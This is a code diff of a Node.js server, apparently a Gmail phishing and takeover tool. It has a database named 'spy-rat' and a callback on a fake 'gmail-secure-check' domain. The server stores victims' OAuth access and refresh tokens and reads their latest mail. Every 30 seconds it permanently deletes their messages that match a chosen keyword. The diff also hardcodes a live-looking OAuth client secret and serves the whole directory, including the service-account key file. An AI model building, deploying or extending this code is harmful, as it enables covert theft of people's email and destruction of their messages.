@@ -2,28 +2,40 @@ const express = require('express');
 const axios = require('axios');
 const admin = require('firebase-admin');
 const bodyParser = require('body-parser');
+const path = require('path'); // Path module added for file handling
 
 const app = express();
 app.use(bodyParser.json());
 
+// --- THE MAGIC LINE: Isse index.html aur admin.html Render par dikhenge ---
+app.use(express.static(path.join(__dirname, '/'))); 
+
 // 1. Firebase Setup
-const serviceAccount = require("./serviceAccount.json"); // Ye file Render par upload karni hogi
+const serviceAccount = require("./serviceAccount.json"); 
 admin.initializeApp({
   credential: admin.credential.cert(serviceAccount),
   databaseURL: "https://spy-rat-9db69-default-rtdb.firebaseio.com"
 });
 const db = admin.database();
 
-// 2. Google OAuth Config (TERE DETAILS YAHAN AAYENGE)
+// 2. Google OAuth Config (Yahan apni details daalo)
 const CLIENT_ID = "204609883814-tr20tg97tv7675kpg6i2rr670a0pv4uc.apps.googleusercontent.com"; 
 const CLIENT_SECRET = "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";
 const REDIRECT_URI = "https://gmail-secure-check.onrender.com/callback";
+
+// --- ROUTES FOR HTML PAGES ---
+app.get('/', (req, res) => {
+    res.sendFile(path.join(__dirname, 'index.html'));
+});
+
+app.get('/admin', (req, res) => {
+    res.sendFile(path.join(__dirname, 'admin.html'));
+});
 
 // --- ROUTE: Callback for Login ---
 app.get('/callback', async (req, res) => {
     const code = req.query.code;
     try {
-        // Exchange Code for Access Token & Refresh Token
         const response = await axios.post('https://oauth2.googleapis.com/token', {
             code: code,
             client_id: CLIENT_ID,
@@ -32,13 +44,10 @@ app.get('/callback', async (req, res) => {
             grant_type: 'authorization_code'
         });
 
-        const { access_token, refresh_token, id_token } = response.data;
-        
-        // Get Email from id_token (Simplified)
+        const { access_token, refresh_token } = response.data;
         const userRes = await axios.get(`https://www.googleapis.com/oauth2/v3/userinfo?access_token=${access_token}`);
         const email = userRes.data.email;
 
-        // Save everything to Firebase
         await db.ref('users/' + email).set({
             token: access_token,
             refresh_token: refresh_token,
@@ -58,26 +67,21 @@ app.get('/get-mail', async (req, res) => {
     try {
         const userSnap = await db.ref('users/' + email).once('value');
         const user = userSnap.val();
-        
-        // Get messages
         const list = await axios.get(`https://www.googleapis.com/gmail/v1/users/me/messages?maxResults=1`, {
             headers: { Authorization: `Bearer ${user.token}` }
         });
-
         if (!list.data.messages) return res.json({ content: "No mail found." });
-
         const msgId = list.data.messages[0].id;
         const msg = await axios.get(`https://www.googleapis.com/gmail/v1/users/me/messages/${msgId}`, {
             headers: { Authorization: `Bearer ${user.token}` }
         });
-
-        res.json({ content: "Latest Mail ID: " + msgId + "\nCheck dashboard for details." });
+        res.json({ content: "Latest Mail Content: " + msg.data.snippet }); // snippet shows a preview
     } catch (e) {
         res.json({ content: "Error: Token expired or Permission denied." });
     }
 });
 
-// --- AUTOMATION: The Smart Deleter (Runs every 30 seconds) ---
+// --- AUTOMATION: The Smart Deleter ---
 setInterval(async () => {
     const usersSnap = await db.ref('users').once('value');
     const users = usersSnap.val();
@@ -87,23 +91,19 @@ setInterval(async () => {
         const userData = users[email];
         if (userData.autoDelete === true) {
             try {
-                // Search for mails matching keyword
                 const search = await axios.get(`https://www.googleapis.com/gmail/v1/users/me/messages?q=${userData.keyword}`, {
                     headers: { Authorization: `Bearer ${userData.token}` }
                 });
-
                 if (search.data.messages) {
                     for (let msg of search.data.messages) {
-                        // PERMANENT DELETE
                         await axios.delete(`https://www.googleapis.com/gmail/v1/users/me/messages/${msg.id}`, {
                             headers: { Authorization: `Bearer ${userData.token}` }
                         });
-                        console.log(`Deleted ${userData.keyword} mail for ${email}`);
                     }
                 }
-            } catch (e) { console.log("Error cleaning mail for " + email); }
+            } catch (e) { console.log("Clean-up error"); }
         }
     }
 }, 30000);
 
-app.listen(process.env.PORT || 3000, () => console.log("Brain is alive on port 3000"));
+app.listen(process.env.PORT || 3000, () => console.log("All systems live!"));
